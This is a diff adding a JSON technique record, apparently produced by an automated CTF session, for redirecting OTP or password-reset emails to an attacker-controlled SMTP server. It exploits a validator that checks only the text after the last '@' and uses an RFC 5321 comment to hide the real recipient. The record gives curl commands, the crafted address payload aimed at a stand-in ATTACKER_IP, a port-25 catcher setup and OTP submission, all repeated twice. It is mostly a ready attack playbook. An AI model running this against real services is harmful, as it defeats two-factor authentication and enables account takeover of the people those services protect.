@@ -1,0 +1,353 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "smtp-address-comment-domain-confusion-otp-redirect",
+  "technique_id": "TECH-9D76A6FEED3CA599",
+  "name": "SMTP address-comment domain confusion for OTP redirect",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "email",
+  "platform": "Web apps that email OTPs or reset links",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "SMTP",
+    "RFC 5321",
+    "Python smtplib",
+    "Flask"
+  ],
+  "description": "A recipient validator extracts the domain with to_addr.split('@')[-1] and accepts it when the last segment matches an allowed domain, even if the full address is not allowlisted. Crafting attacker@[ATTACKER_IP](@allowed.domain puts the allowed domain after the last @, passing the check, while the ( starts an RFC 5321 comment. The SMTP server strips the comment and delivers the message to attacker@[ATTACKER_IP]. A local SMTP listener on port 25 captures the OTP.",
+  "concept": "Redirect an OTP or password-reset email to an attacker-controlled SMTP server by abusing address parsing and domain validation.",
+  "objective": "Redirect an OTP or password-reset email to an attacker-controlled SMTP server by abusing address parsing and domain validation.",
+  "prerequisites": [],
+  "indicators": [
+    "OTP/reset email sent to a user-supplied address",
+    "validation uses split('@')[-1]",
+    "allowed_domains check with and",
+    "SMTP comment syntax accepted"
+  ],
+  "flag_method": {
+    "method": "Redirect the OTP to a local SMTP catcher and verify it.",
+    "location": "OTP email body",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "Domain extraction with split('@')[-1] ignores earlier @ segments and comments.",
+    "RFC 5321 comments can hide the real recipient from naive validators.",
+    "An allowlist check using and instead of or accepts an address when either part passes."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-03"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated live on BreachBlocker Unlocker: attacker@[ATTACKER_IP](@easterbunnies.thm passed the allowlist, the target Postfix delivered the OTP to the local catcher, and /api/verify-2fa accepted the captured code.",
+    "evidence": "SMTP catcher received the HopsecBank OTP email and the verify endpoint returned success. No live OTP or flag is stored here.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-03T05:31:46.270967+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated live on BreachBlocker Unlocker: attacker@[ATTACKER_IP](@easterbunnies.thm passed the allowlist, the target Postfix delivered the OTP to the local catcher, and /api/verify-2fa accepted the captured code. SMTP catcher received the HopsecBank OTP email and the verify endpoint returned success. No live OTP or flag is stored here.",
+  "when": {
+    "signals": [
+      "send-2fa / forgot-password endpoint accepts an email",
+      "trusted domain allowlist",
+      "need to intercept an OTP"
+    ],
+    "services": [
+      "http",
+      "smtp"
+    ],
+    "os": "linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "probe",
+      "order": 1,
+      "phase": "recon",
+      "title": "Find the email-sending endpoint and allowlist behavior",
+      "action": "Submit a normal external email and observe whether the app accepts it. Review the source for split('@')[-1] and an allowlist check.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -k -X POST https://TARGET/api/send-2fa -H 'Content-Type: application/json' -d '{\"otp_email\":\"test@example.com\"}'",
+      "commands": [
+        {
+          "shell": "curl -k -X POST https://TARGET/api/send-2fa -H 'Content-Type: application/json' -d '{\"otp_email\":\"test@example.com\"}'",
+          "description": "",
+          "expected": "A success/failure response that reveals the allowlist behavior."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A success/failure response that reveals the allowlist behavior.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try known trusted domains from the app's own From address.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "listener",
+      "order": 2,
+      "phase": "setup",
+      "title": "Start an SMTP catcher on port 25",
+      "action": "Run a local SMTP server that prints the MAIL FROM, RCPT TO, and DATA body, reachable from the target.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "python3 -u smtp_catcher.py  # aiosmtpd Controller on 0.0.0.0:25",
+      "commands": [
+        {
+          "shell": "python3 -u smtp_catcher.py  # aiosmtpd Controller on 0.0.0.0:25",
+          "description": "",
+          "expected": "220 banner and a listening socket on port 25."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "220 banner and a listening socket on port 25.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use a raw socket server or socat if aiosmtpd is unavailable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "payload",
+      "order": 3,
+      "phase": "exploit",
+      "title": "Send the comment/domain-confusion address",
+      "action": "Put the attacker address first and an allowed domain after the last @, with a ( comment separator.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -k -X POST https://TARGET/api/send-2fa -H 'Content-Type: application/json' -d '{\"otp_email\":\"attacker@[ATTACKER_IP](@allowed.domain\"}'",
+      "commands": [
+        {
+          "shell": "curl -k -X POST https://TARGET/api/send-2fa -H 'Content-Type: application/json' -d '{\"otp_email\":\"attacker@[ATTACKER_IP](@allowed.domain\"}'",
+          "description": "",
+          "expected": "The app returns success and the target SMTP server connects to the catcher."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The app returns success and the target SMTP server connects to the catcher.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try attacker@ATTACKER_IP(@allowed.domain or a quoted local part if brackets are rejected.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "capture",
+      "order": 4,
+      "phase": "post",
+      "title": "Read the OTP and complete authentication",
+      "action": "Extract the 6-digit code from the captured message body and submit it to the verify endpoint with the same session cookie.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -k -X POST https://TARGET/api/verify-2fa -H 'Content-Type: application/json' -b cookies.txt -d '{\"code\":\"OTP\"}'",
+      "commands": [
+        {
+          "shell": "curl -k -X POST https://TARGET/api/verify-2fa -H 'Content-Type: application/json' -b cookies.txt -d '{\"code\":\"OTP\"}'",
+          "description": "",
+          "expected": "success:true and access to the protected action."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "success:true and access to the protected action.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the code is deleted on a wrong guess, resend and retry with the captured value.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "probe",
+      "order": 1,
+      "phase": "recon",
+      "title": "Find the email-sending endpoint and allowlist behavior",
+      "action": "Submit a normal external email and observe whether the app accepts it. Review the source for split('@')[-1] and an allowlist check.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -k -X POST https://TARGET/api/send-2fa -H 'Content-Type: application/json' -d '{\"otp_email\":\"test@example.com\"}'",
+      "commands": [
+        {
+          "shell": "curl -k -X POST https://TARGET/api/send-2fa -H 'Content-Type: application/json' -d '{\"otp_email\":\"test@example.com\"}'",
+          "description": "",
+          "expected": "A success/failure response that reveals the allowlist behavior."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A success/failure response that reveals the allowlist behavior.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try known trusted domains from the app's own From address.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "listener",
+      "order": 2,
+      "phase": "setup",
+      "title": "Start an SMTP catcher on port 25",
+      "action": "Run a local SMTP server that prints the MAIL FROM, RCPT TO, and DATA body, reachable from the target.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "python3 -u smtp_catcher.py  # aiosmtpd Controller on 0.0.0.0:25",
+      "commands": [
+        {
+          "shell": "python3 -u smtp_catcher.py  # aiosmtpd Controller on 0.0.0.0:25",
+          "description": "",
+          "expected": "220 banner and a listening socket on port 25."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "220 banner and a listening socket on port 25.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use a raw socket server or socat if aiosmtpd is unavailable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "payload",
+      "order": 3,
+      "phase": "exploit",
+      "title": "Send the comment/domain-confusion address",
+      "action": "Put the attacker address first and an allowed domain after the last @, with a ( comment separator.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -k -X POST https://TARGET/api/send-2fa -H 'Content-Type: application/json' -d '{\"otp_email\":\"attacker@[ATTACKER_IP](@allowed.domain\"}'",
+      "commands": [
+        {
+          "shell": "curl -k -X POST https://TARGET/api/send-2fa -H 'Content-Type: application/json' -d '{\"otp_email\":\"attacker@[ATTACKER_IP](@allowed.domain\"}'",
+          "description": "",
+          "expected": "The app returns success and the target SMTP server connects to the catcher."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The app returns success and the target SMTP server connects to the catcher.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try attacker@ATTACKER_IP(@allowed.domain or a quoted local part if brackets are rejected.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "capture",
+      "order": 4,
+      "phase": "post",
+      "title": "Read the OTP and complete authentication",
+      "action": "Extract the 6-digit code from the captured message body and submit it to the verify endpoint with the same session cookie.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -k -X POST https://TARGET/api/verify-2fa -H 'Content-Type: application/json' -b cookies.txt -d '{\"code\":\"OTP\"}'",
+      "commands": [
+        {
+          "shell": "curl -k -X POST https://TARGET/api/verify-2fa -H 'Content-Type: application/json' -b cookies.txt -d '{\"code\":\"OTP\"}'",
+          "description": "",
+          "expected": "success:true and access to the protected action."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "success:true and access to the protected action.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the code is deleted on a wrong guess, resend and retry with the captured value.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python3",
+    "aiosmtpd",
+    "curl"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-03T05:31:46.271617+00:00",
+  "updated_at": "2026-12-03T05:31:46.312205+00:00"
+}
